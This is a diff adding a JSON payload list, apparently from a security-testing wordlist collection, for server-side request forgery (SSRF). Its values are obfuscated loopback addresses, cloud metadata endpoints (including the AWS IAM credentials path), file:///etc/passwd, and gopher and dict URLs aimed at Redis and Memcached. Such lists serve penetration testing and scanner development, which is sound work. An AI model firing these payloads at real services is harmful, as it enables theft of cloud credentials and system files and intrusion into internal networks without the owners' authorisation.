@@ -1,0 +1,28 @@
+{
+  "name": "SSRF hosts and cloud metadata",
+  "category": "ssrf",
+  "purpose": "Point a URL parameter at internal services and cloud metadata endpoints.",
+  "values": [
+    "http://127.0.0.1/",
+    "http://localhost/",
+    "http://127.0.0.1:80/",
+    "http://0.0.0.0/",
+    "http://[::1]/",
+    "http://127.1/",
+    "http://0177.0.0.1/",
+    "http://2130706433/",
+    "http://169.254.169.254/latest/meta-data/",
+    "http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+    "http://169.254.169.254/metadata/v1/",
+    "http://metadata.google.internal/computeMetadata/v1/",
+    "http://169.254.169.254/metadata/instance?api-version=2021-02-01",
+    "http://100.100.100.100/latest/meta-data/",
+    "http://localhost:22/",
+    "http://localhost:6379/",
+    "file:///etc/passwd",
+    "gopher://127.0.0.1:6379/_",
+    "dict://127.0.0.1:11211/",
+    "http://internal/",
+    "http://169.254.169.254.nip.io/"
+  ]
+}
